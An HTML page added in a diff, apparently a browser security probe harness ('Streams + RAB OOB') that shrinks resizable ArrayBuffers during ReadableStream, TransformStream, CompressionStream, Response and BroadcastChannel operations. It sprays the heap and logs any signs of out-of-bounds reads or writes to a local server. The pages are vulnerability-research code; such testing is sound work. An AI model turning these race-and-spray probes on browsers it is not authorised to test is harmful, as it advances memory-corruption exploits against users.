@@ -1,0 +1,756 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S16STR</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:12px;margin-top:10px;white-space:pre;max-height:90vh;overflow-y:auto"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){var d=document.getElementById("s");d.textContent+=s+"\n";d.scrollTop=d.scrollHeight;}
+function hexbyte(b){return ("0"+b.toString(16)).slice(-2);}
+var BBB=new ArrayBuffer(8),FFF=new Float64Array(BBB),UUU=new Uint8Array(BBB);
+function f2hex(f){FFF[0]=f;var h="";for(var i=7;i>=0;i--)h+=("0"+UUU[i].toString(16)).slice(-2);return "0x"+h;}
+function hexdump(u8,off,len){var h="";for(var i=off;i<Math.min(off+len,u8.length);i++)h+=hexbyte(u8[i]);return h;}
+
+var tests=[];
+var tIdx=0;
+var nextCalled=false;
+var watchdog=null;
+function next(){
+  if(nextCalled)return;
+  nextCalled=true;
+  if(watchdog){clearTimeout(watchdog);watchdog=null;}
+  if(tIdx<tests.length){
+    var t=tests[tIdx++];
+    S("["+tIdx+"/"+tests.length+"] "+t.name);
+    nextCalled=false;
+    watchdog=setTimeout(function(){
+      if(!nextCalled){L(t.name+": WATCHDOG 15s");next();}
+    },15000);
+    try{t.fn();}catch(e){L(t.name+": UNCAUGHT: "+e.message);next();}
+  }else{
+    S("ALL DONE");
+    L("=== S16STR ALL DONE ===");
+    try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s16str"}');}catch(e){}
+  }
+}
+
+function go(){
+document.getElementById("b").style.display="none";
+S("running "+tests.length+" tests...");
+L("=== S16STR: Streams + RAB OOB ===");
+next();
+}
+
+// ====== SA: ReadableStream BYOB basic check ======
+tests.push({name:"SA-byob-check", fn:function(){
+  L("--- SA: BYOB reader availability ---");
+  try{
+    // Check if BYOB mode is supported
+    var rs = new ReadableStream({
+      type: "bytes",
+      pull: function(controller){
+        controller.enqueue(new Uint8Array([1,2,3,4]));
+        controller.close();
+      }
+    });
+    L("SA: bytes stream created");
+
+    try{
+      var reader = rs.getReader({mode:"byob"});
+      L("SA: *** BYOB READER AVAILABLE ***");
+
+      var buf = new Uint8Array(16);
+      reader.read(buf).then(function(result){
+        L("SA: BYOB read: done="+result.done+" value.length="+result.value.length);
+        L("SA: data="+hexdump(result.value,0,result.value.length));
+        reader.releaseLock();
+        next();
+      }).catch(function(e){L("SA: BYOB read err: "+e.message);next();});
+    }catch(e){
+      L("SA: BYOB not supported: "+e.message);
+      // Fallback: default reader
+      var reader2 = rs.getReader();
+      reader2.read().then(function(result){
+        L("SA: default read: done="+result.done);
+        if(result.value) L("SA: value type="+Object.prototype.toString.call(result.value)+" len="+result.value.length);
+        reader2.releaseLock();
+        next();
+      }).catch(function(e){L("SA: default read err: "+e.message);next();});
+    }
+  }catch(e){L("SA: "+e.message);next();}
+}});
+
+// ====== SB: BYOB reader + RAB resize in pull ======
+tests.push({name:"SB-byob-rab", fn:function(){
+  L("--- SB: BYOB + RAB resize ---");
+  try{
+    var rab = new ArrayBuffer(256, {maxByteLength: 256});
+    var view = new Uint8Array(rab);
+    for(var i=0;i<256;i++) view[i] = 0;
+
+    var pullCount = 0;
+    var rs = new ReadableStream({
+      type: "bytes",
+      pull: function(controller){
+        pullCount++;
+        L("SB: pull called #"+pullCount);
+        if(pullCount === 1){
+          L("SB: shrinking RAB 256->8 in pull");
+          rab.resize(8);
+          // Enqueue more data than the shrunken buffer
+          var data = new Uint8Array(256);
+          for(var i=0;i<256;i++) data[i] = 0xAA;
+          try{
+            controller.enqueue(data);
+            L("SB: enqueue 256B after shrink OK");
+          }catch(e2){
+            L("SB: enqueue err: "+e2.message);
+          }
+          controller.close();
+        }
+      }
+    });
+
+    try{
+      var reader = rs.getReader({mode:"byob"});
+      reader.read(view).then(function(result){
+        L("SB: read done="+result.done);
+        if(result.value){
+          L("SB: result.value.length="+result.value.length);
+          L("SB: result.value.buffer.byteLength="+result.value.buffer.byteLength);
+          // Check if data was written beyond 8 bytes
+          var aCount=0;
+          for(var i=0;i<result.value.length;i++) if(result.value[i]===0xAA) aCount++;
+          L("SB: 0xAA bytes="+aCount);
+          if(aCount > 8) L("SB: *** OOB WRITE VIA BYOB ***");
+        }
+        // Check if original RAB was affected
+        L("SB: rab.byteLength="+rab.byteLength);
+        rab.resize(256);
+        var check = new Uint8Array(rab);
+        var written=0;
+        for(var i=8;i<256;i++) if(check[i]!==0) written++;
+        L("SB: bytes beyond 8 after regrow: "+written);
+        if(written>0) L("SB: *** OOB WRITE PERSISTED ***");
+        next();
+      }).catch(function(e){L("SB: read err: "+e.message);next();});
+    }catch(e){
+      L("SB: no BYOB, trying default reader");
+      var reader2 = rs.getReader();
+      reader2.read().then(function(r){L("SB: default read done");next();}).catch(function(e){L("SB: "+e.message);next();});
+    }
+  }catch(e){L("SB: "+e.message);next();}
+}});
+
+// ====== SC: ReadableStream default + RAB view ======
+tests.push({name:"SC-stream-rab", fn:function(){
+  L("--- SC: ReadableStream + RAB view enqueue ---");
+  try{
+    var rab = new ArrayBuffer(256, {maxByteLength: 256});
+    var u8 = new Uint8Array(rab);
+    for(var i=0;i<256;i++) u8[i] = 0xCC;
+
+    // Stream that enqueues a RAB-backed view, then source resizes
+    var rs = new ReadableStream({
+      start: function(controller){
+        controller.enqueue(u8); // enqueue RAB-backed view
+        L("SC: enqueued RAB view, now shrinking");
+        rab.resize(8);
+        controller.close();
+      }
+    });
+
+    var reader = rs.getReader();
+    reader.read().then(function(result){
+      if(result.value){
+        L("SC: got chunk: type="+Object.prototype.toString.call(result.value)+" len="+result.value.length);
+        if(result.value.length > 8){
+          L("SC: *** CHUNK LARGER THAN SHRUNKEN RAB ***");
+          var ccCount=0, zeroCount=0, otherCount=0;
+          for(var i=0;i<result.value.length;i++){
+            if(result.value[i]===0xCC) ccCount++;
+            else if(result.value[i]===0) zeroCount++;
+            else otherCount++;
+          }
+          L("SC: 0xCC="+ccCount+" zero="+zeroCount+" other="+otherCount);
+          if(otherCount>0) L("SC: *** UNKNOWN DATA ***");
+        }
+        L("SC: first 32B: "+hexdump(result.value,0,32));
+      }
+      next();
+    }).catch(function(e){L("SC: read err: "+e.message);next();});
+  }catch(e){L("SC: "+e.message);next();}
+}});
+
+// ====== SD: CompressionStream + DecompressionStream ======
+tests.push({name:"SD-compress", fn:function(){
+  L("--- SD: CompressionStream ---");
+  try{
+    // Compress data
+    var input = new Uint8Array(1024);
+    for(var i=0;i<1024;i++) input[i] = i % 256;
+
+    var cs = new CompressionStream("gzip");
+    var writer = cs.writable.getWriter();
+    var reader = cs.readable.getReader();
+
+    var compressed = [];
+    function readCompressed(){
+      reader.read().then(function(result){
+        if(result.done){
+          var totalLen = 0;
+          for(var i=0;i<compressed.length;i++) totalLen += compressed[i].length;
+          L("SD: compressed "+input.length+"B -> "+totalLen+"B in "+compressed.length+" chunks");
+
+          // Now decompress
+          testDecompress(compressed, totalLen);
+        }else{
+          compressed.push(result.value);
+          readCompressed();
+        }
+      }).catch(function(e){L("SD: read err: "+e.message);next();});
+    }
+
+    writer.write(input).then(function(){
+      return writer.close();
+    }).then(function(){
+      readCompressed();
+    }).catch(function(e){L("SD: write err: "+e.message);next();});
+
+    function testDecompress(chunks, totalLen){
+      L("SD: testing decompression");
+      var ds = new DecompressionStream("gzip");
+      var dwriter = ds.writable.getWriter();
+      var dreader = ds.readable.getReader();
+
+      var decompressed = [];
+      function readDecompressed(){
+        dreader.read().then(function(result){
+          if(result.done){
+            var total = 0;
+            for(var i=0;i<decompressed.length;i++) total += decompressed[i].length;
+            L("SD: decompressed -> "+total+"B");
+
+            // Check data integrity
+            var flat = new Uint8Array(total);
+            var off=0;
+            for(var i=0;i<decompressed.length;i++){
+              flat.set(decompressed[i], off);
+              off += decompressed[i].length;
+            }
+
+            var match=0, mismatch=0;
+            for(var i=0;i<Math.min(flat.length, input.length);i++){
+              if(flat[i] === input[i]) match++;
+              else mismatch++;
+            }
+            L("SD: match="+match+" mismatch="+mismatch);
+
+            // Check for extra bytes beyond original
+            if(flat.length > input.length){
+              L("SD: *** EXTRA BYTES: "+(flat.length-input.length)+" ***");
+              L("SD: extra: "+hexdump(flat, input.length, 32));
+            }
+            next();
+          }else{
+            decompressed.push(result.value);
+            readDecompressed();
+          }
+        }).catch(function(e){L("SD: decompress read err: "+e.message);next();});
+      }
+
+      // Write all compressed chunks
+      var writeNext = function(idx){
+        if(idx >= chunks.length){
+          dwriter.close().then(readDecompressed).catch(function(e){L("SD: dclose err: "+e.message);next();});
+        }else{
+          dwriter.write(chunks[idx]).then(function(){writeNext(idx+1);}).catch(function(e){L("SD: dwrite err: "+e.message);next();});
+        }
+      };
+      writeNext(0);
+    }
+  }catch(e){L("SD: "+e.message);next();}
+}});
+
+// ====== SE: DecompressionStream with crafted gzip ======
+tests.push({name:"SE-decompress-crafted", fn:function(){
+  L("--- SE: crafted gzip decompression ---");
+  try{
+    // Minimal gzip: header + deflate block saying "256 zeros" + trailer
+    // This tests if decompressor output buffer is properly initialized
+
+    // Compress a known pattern, then decompress into RAB
+    var pattern = new Uint8Array(4096);
+    for(var i=0;i<4096;i++) pattern[i] = 0xBB;
+
+    var cs = new CompressionStream("gzip");
+    var cw = cs.writable.getWriter();
+    var cr = cs.readable.getReader();
+
+    var compData = [];
+    function readComp(){
+      cr.read().then(function(r){
+        if(r.done){
+          // Got compressed data, now decompress into RAB-backed writable
+          decompIntoRAB(compData);
+        }else{
+          compData.push(r.value);
+          readComp();
+        }
+      }).catch(function(e){L("SE: comp read err: "+e.message);next();});
+    }
+    cw.write(pattern).then(function(){return cw.close();}).then(readComp).catch(function(e){L("SE: comp err: "+e.message);next();});
+
+    function decompIntoRAB(chunks){
+      var ds = new DecompressionStream("gzip");
+      var dw = ds.writable.getWriter();
+      var dr = ds.readable.getReader();
+
+      var rab = new ArrayBuffer(4096, {maxByteLength: 4096});
+      var rabView = new Uint8Array(rab);
+      var writeOffset = 0;
+
+      function readDecomp(){
+        dr.read().then(function(r){
+          if(r.done){
+            L("SE: decompressed, wrote "+writeOffset+" bytes into RAB");
+            // Now shrink RAB, spray, grow back, check
+            rab.resize(16);
+            for(var j=0;j<500;j++){
+              var tmp = new ArrayBuffer(4096);
+              var tu = new Uint8Array(tmp);
+              for(var k=0;k<4096;k++) tu[k] = 0xDE;
+            }
+            rab.resize(4096);
+            var check = new Uint8Array(rab);
+            var bbCount=0, deCount=0, zeroCount=0, otherCount=0;
+            for(var i=16;i<4096;i++){
+              if(check[i]===0xBB) bbCount++;
+              else if(check[i]===0xDE) deCount++;
+              else if(check[i]===0) zeroCount++;
+              else otherCount++;
+            }
+            L("SE: after shrink+spray+grow: 0xBB="+bbCount+" 0xDE="+deCount+" zero="+zeroCount+" other="+otherCount);
+            if(deCount>0) L("SE: *** SPRAY DATA IN RAB ***");
+            if(bbCount>0) L("SE: original data preserved (expected: zeroed)");
+            next();
+          }else{
+            // Write decompressed data into RAB
+            var chunk = r.value;
+            if(writeOffset + chunk.length <= rabView.length){
+              rabView.set(chunk, writeOffset);
+              writeOffset += chunk.length;
+            }
+            readDecomp();
+          }
+        }).catch(function(e){L("SE: decomp read err: "+e.message);next();});
+      }
+
+      var writeChunks = function(idx){
+        if(idx >= chunks.length){
+          dw.close().then(readDecomp).catch(function(e){L("SE: dclose err: "+e.message);next();});
+        }else{
+          dw.write(chunks[idx]).then(function(){writeChunks(idx+1);}).catch(function(e){L("SE: dwrite err: "+e.message);next();});
+        }
+      };
+      writeChunks(0);
+    }
+  }catch(e){L("SE: "+e.message);next();}
+}});
+
+// ====== SF: TransformStream + RAB TOCTOU ======
+tests.push({name:"SF-transform-rab", fn:function(){
+  L("--- SF: TransformStream + RAB ---");
+  try{
+    var rab = new ArrayBuffer(256, {maxByteLength: 256});
+    var u8 = new Uint8Array(rab);
+    for(var i=0;i<256;i++) u8[i] = 0xEE;
+
+    var transformCount = 0;
+    var ts = new TransformStream({
+      transform: function(chunk, controller){
+        transformCount++;
+        L("SF: transform #"+transformCount+" chunk.length="+chunk.length);
+        if(transformCount === 1){
+          // Resize the RAB that the chunk came from
+          L("SF: shrinking source RAB 256->8");
+          rab.resize(8);
+        }
+        controller.enqueue(chunk);
+      }
+    });
+
+    var writer = ts.writable.getWriter();
+    var reader = ts.readable.getReader();
+
+    // Write RAB-backed view through transform
+    writer.write(u8).then(function(){
+      return writer.close();
+    }).catch(function(e){L("SF: write err: "+e.message);});
+
+    function readResult(){
+      reader.read().then(function(r){
+        if(r.done){
+          L("SF: stream done, transforms="+transformCount);
+          next();
+        }else{
+          L("SF: output chunk len="+r.value.length);
+          if(r.value.length > 8){
+            L("SF: *** OUTPUT LARGER THAN SHRUNKEN RAB ***");
+            var eeCount=0, zeroCount=0, otherCount=0;
+            for(var i=0;i<r.value.length;i++){
+              if(r.value[i]===0xEE) eeCount++;
+              else if(r.value[i]===0) zeroCount++;
+              else otherCount++;
+            }
+            L("SF: 0xEE="+eeCount+" zero="+zeroCount+" other="+otherCount);
+            if(otherCount>0){
+              L("SF: *** UNKNOWN DATA ***");
+              L("SF: "+hexdump(r.value,0,64));
+            }
+          }
+          readResult();
+        }
+      }).catch(function(e){L("SF: read err: "+e.message);next();});
+    }
+    readResult();
+  }catch(e){L("SF: "+e.message);next();}
+}});
+
+// ====== SG: Response + RAB body ======
+tests.push({name:"SG-response-rab", fn:function(){
+  L("--- SG: Response constructor + RAB ---");
+  try{
+    var rab = new ArrayBuffer(256, {maxByteLength: 256});
+    var u8 = new Uint8Array(rab);
+    for(var i=0;i<256;i++) u8[i] = 0xDD;
+
+    // Create Response from RAB-backed view
+    var resp = new Response(u8);
+    L("SG: Response created");
+
+    // Shrink RAB before reading body
+    rab.resize(8);
+    L("SG: RAB shrunk to "+rab.byteLength);
+
+    // Spray
+    for(var j=0;j<500;j++){
+      var tmp = new ArrayBuffer(256);
+      var tu = new Uint8Array(tmp);
+      for(var k=0;k<256;k++) tu[k] = 0xAF;
+    }
+
+    resp.arrayBuffer().then(function(ab){
+      var result = new Uint8Array(ab);
+      L("SG: response body length="+result.length);
+      var ddCount=0, afCount=0, zeroCount=0, otherCount=0;
+      for(var i=0;i<result.length;i++){
+        if(result[i]===0xDD) ddCount++;
+        else if(result[i]===0xAF) afCount++;
+        else if(result[i]===0) zeroCount++;
+        else otherCount++;
+      }
+      L("SG: 0xDD="+ddCount+" 0xAF="+afCount+" zero="+zeroCount+" other="+otherCount);
+      if(afCount>0) L("SG: *** SPRAY DATA IN RESPONSE BODY ***");
+      if(otherCount>0){
+        L("SG: *** UNKNOWN DATA ***");
+        for(var i=0;i<result.length;i++){
+          if(result[i]!==0xDD&&result[i]!==0){
+            L("SG: offset "+i+": "+hexdump(result,i,16));
+            break;
+          }
+        }
+      }
+      next();
+    }).catch(function(e){L("SG: arrayBuffer err: "+e.message);next();});
+  }catch(e){L("SG: "+e.message);next();}
+}});
+
+// ====== SH: Blob.stream() + RAB ======
+tests.push({name:"SH-blob-stream", fn:function(){
+  L("--- SH: Blob.stream() ---");
+  try{
+    if(!Blob.prototype.stream){
+      L("SH: Blob.stream not available");
+      next();return;
+    }
+
+    var data = new Uint8Array(1024);
+    for(var i=0;i<1024;i++) data[i] = 0x42;
+
+    // Create Blob properly (using .buffer to avoid toString issue)
+    var blob = new Blob([data.buffer]);
+    L("SH: blob.size="+blob.size);
+
+    var stream = blob.stream();
+    var reader = stream.getReader();
+    var chunks = [];
+
+    function readBlob(){
+      reader.read().then(function(r){
+        if(r.done){
+          var total=0;
+          for(var i=0;i<chunks.length;i++) total+=chunks[i].length;
+          L("SH: blob stream total="+total+" chunks="+chunks.length);
+
+          // Check data
+          if(chunks.length>0){
+            var c0=chunks[0];
+            var b42=0,other=0;
+            for(var i=0;i<c0.length;i++){
+              if(c0[i]===0x42) b42++;
+              else other++;
+            }
+            L("SH: chunk0: 0x42="+b42+" other="+other);
+            if(other>0) L("SH: *** UNEXPECTED DATA ***");
+          }
+          next();
+        }else{
+          chunks.push(r.value);
+          readBlob();
+        }
+      }).catch(function(e){L("SH: stream read err: "+e.message);next();});
+    }
+    readBlob();
+  }catch(e){L("SH: "+e.message);next();}
+}});
+
+// ====== SI: fetch() into ReadableStream + RAB pipe ======
+tests.push({name:"SI-fetch-stream", fn:function(){
+  L("--- SI: fetch body stream ---");
+  try{
+    fetch("/stage16-streams.html").then(function(resp){
+      L("SI: fetch status="+resp.status);
+      L("SI: content-length="+resp.headers.get("content-length"));
+
+      if(!resp.body){
+        L("SI: resp.body not available (no streaming)");
+        next();return;
+      }
+
+      var reader = resp.body.getReader();
+      var totalBytes = 0;
+      var chunkCount = 0;
+
+      function readFetch(){
+        reader.read().then(function(r){
+          if(r.done){
+            L("SI: stream done, chunks="+chunkCount+" total="+totalBytes);
+            next();
+          }else{
+            chunkCount++;
+            totalBytes += r.value.length;
+            if(chunkCount <= 3){
+              L("SI: chunk"+chunkCount+" len="+r.value.length);
+            }
+            readFetch();
+          }
+        }).catch(function(e){L("SI: read err: "+e.message);next();});
+      }
+      readFetch();
+    }).catch(function(e){L("SI: fetch err: "+e.message);next();});
+  }catch(e){L("SI: "+e.message);next();}
+}});
+
+// ====== SJ: WebSocket binary ======
+tests.push({name:"SJ-websocket", fn:function(){
+  L("--- SJ: WebSocket binary check ---");
+  try{
+    // Try connecting to our server (may not have WS support)
+    var ws = new WebSocket("ws://10.42.0.1:80/ws");
+    ws.binaryType = "arraybuffer";
+    var wsTimeout = setTimeout(function(){
+      L("SJ: WebSocket timeout (server may not support WS)");
+      try{ws.close();}catch(e){}
+      next();
+    },3000);
+
+    ws.onopen = function(){
+      L("SJ: WebSocket connected");
+      ws.send("test");
+      ws.send(new ArrayBuffer(64));
+    };
+    ws.onmessage = function(e){
+      if(e.data instanceof ArrayBuffer){
+        var u = new Uint8Array(e.data);
+        var nz=0;
+        for(var i=0;i<u.length;i++) if(u[i]!==0) nz++;
+        L("SJ: binary msg len="+u.length+" nz="+nz);
+      }else{
+        L("SJ: text msg len="+e.data.length);
+      }
+    };
+    ws.onerror = function(){
+      L("SJ: WebSocket error");
+      clearTimeout(wsTimeout);
+      next();
+    };
+    ws.onclose = function(){
+      L("SJ: WebSocket closed");
+      clearTimeout(wsTimeout);
+      next();
+    };
+  }catch(e){L("SJ: "+e.message);next();}
+}});
+
+// ====== SK: BroadcastChannel + RAB structured clone ======
+tests.push({name:"SK-broadcast", fn:function(){
+  L("--- SK: BroadcastChannel ---");
+  try{
+    var bc1 = new BroadcastChannel("test_rab");
+    var bc2 = new BroadcastChannel("test_rab");
+
+    var received = false;
+    bc2.onmessage = function(e){
+      received = true;
+      if(e.data instanceof ArrayBuffer){
+        var u = new Uint8Array(e.data);
+        L("SK: received AB len="+u.length);
+        var ddCount=0, otherCount=0;
+        for(var i=0;i<u.length;i++){
+          if(u[i]===0xDD) ddCount++;
+          else if(u[i]!==0) otherCount++;
+        }
+        L("SK: 0xDD="+ddCount+" other="+otherCount);
+        if(u.length > 8 && otherCount > 0){
+          L("SK: *** UNEXPECTED DATA IN BROADCAST ***");
+          L("SK: "+hexdump(u,0,64));
+        }
+      }else if(e.data && e.data.buf instanceof ArrayBuffer){
+        var u2 = new Uint8Array(e.data.buf);
+        L("SK: received obj.buf len="+u2.length);
+        var ddCount2=0;
+        for(var i=0;i<u2.length;i++) if(u2[i]===0xDD) ddCount2++;
+        L("SK: 0xDD="+ddCount2);
+      }
+      bc1.close();
+      bc2.close();
+      next();
+    };
+
+    // Send RAB via broadcast (triggers structured clone)
+    var rab = new ArrayBuffer(256, {maxByteLength: 256});
+    var u8 = new Uint8Array(rab);
+    for(var i=0;i<256;i++) u8[i] = 0xDD;
+
+    // TOCTOU: send object with RAB + getter that shrinks
+    var obj = {buf: rab};
+    Object.defineProperty(obj, "trigger", {
+      enumerable: true,
+      get: function(){
+        rab.resize(8);
+        return 1;
+      }
+    });
+
+    bc1.postMessage(obj);
+    L("SK: broadcast sent, rab.byteLength="+rab.byteLength);
+
+    setTimeout(function(){
+      if(!received){
+        L("SK: no response in 3s");
+        bc1.close();bc2.close();
+        next();
+      }
+    },3000);
+  }catch(e){L("SK: "+e.message);next();}
+}});
+
+// ====== SL: Pipe RAB through CompressionStream ======
+tests.push({name:"SL-compress-rab", fn:function(){
+  L("--- SL: compress RAB view + shrink ---");
+  try{
+    var rab = new ArrayBuffer(1024, {maxByteLength: 1024});
+    var u8 = new Uint8Array(rab);
+    for(var i=0;i<1024;i++) u8[i] = 0xFF;
+
+    var cs = new CompressionStream("deflate-raw");
+    var writer = cs.writable.getWriter();
+    var reader = cs.readable.getReader();
+
+    // Write RAB view, then immediately shrink
+    writer.write(u8).then(function(){
+      L("SL: write accepted, shrinking RAB 1024->8");
+      rab.resize(8);
+      return writer.close();
+    }).then(function(){
+      L("SL: writer closed");
+    }).catch(function(e){L("SL: write err: "+e.message);});
+
+    var compChunks = [];
+    function readComp(){
+      reader.read().then(function(r){
+        if(r.done){
+          var total=0;
+          for(var i=0;i<compChunks.length;i++) total+=compChunks[i].length;
+          L("SL: compressed total="+total+" chunks="+compChunks.length);
+
+          // Decompress to check what was actually compressed
+          var ds = new DecompressionStream("deflate-raw");
+          var dw = ds.writable.getWriter();
+          var dr = ds.readable.getReader();
+          var decompChunks = [];
+
+          function readDecomp(){
+            dr.read().then(function(r2){
+              if(r2.done){
+                var dtotal=0;
+                for(var i=0;i<decompChunks.length;i++) dtotal+=decompChunks[i].length;
+                L("SL: decompressed total="+dtotal);
+
+                // Check content
+                var flat = new Uint8Array(dtotal);
+                var off=0;
+                for(var i=0;i<decompChunks.length;i++){
+                  flat.set(decompChunks[i],off);
+                  off+=decompChunks[i].length;
+                }
+                var ffCount=0,otherCount=0;
+                for(var i=0;i<flat.length;i++){
+                  if(flat[i]===0xFF) ffCount++;
+                  else if(flat[i]!==0) otherCount++;
+                }
+                L("SL: 0xFF="+ffCount+" other="+otherCount+" (original=1024)");
+                if(ffCount < 1024 && ffCount > 8){
+                  L("SL: compressed partial data (between 8 and 1024)");
+                }
+                if(otherCount>0){
+                  L("SL: *** NON-0xFF DATA — possible OOB read during compress ***");
+                  for(var i=0;i<flat.length;i++){
+                    if(flat[i]!==0xFF&&flat[i]!==0){
+                      L("SL: offset "+i+": "+hexdump(flat,i,32));
+                      break;
+                    }
+                  }
+                }
+                next();
+              }else{
+                decompChunks.push(r2.value);
+                readDecomp();
+              }
+            }).catch(function(e){L("SL: decomp err: "+e.message);next();});
+          }
+
+          var idx=0;
+          function writeDecomp(){
+            if(idx>=compChunks.length){
+              dw.close().then(readDecomp).catch(function(e){L("SL: dclose err: "+e.message);next();});
+            }else{
+              dw.write(compChunks[idx++]).then(writeDecomp).catch(function(e){L("SL: dwrite err: "+e.message);next();});
+            }
+          }
+          writeDecomp();
+        }else{
+          compChunks.push(r.value);
+          readComp();
+        }
+      }).catch(function(e){L("SL: comp read err: "+e.message);next();});
+    }
+    readComp();
+  }catch(e){L("SL: "+e.message);next();}
+}});
+
+</script>
+</body>
+</html>
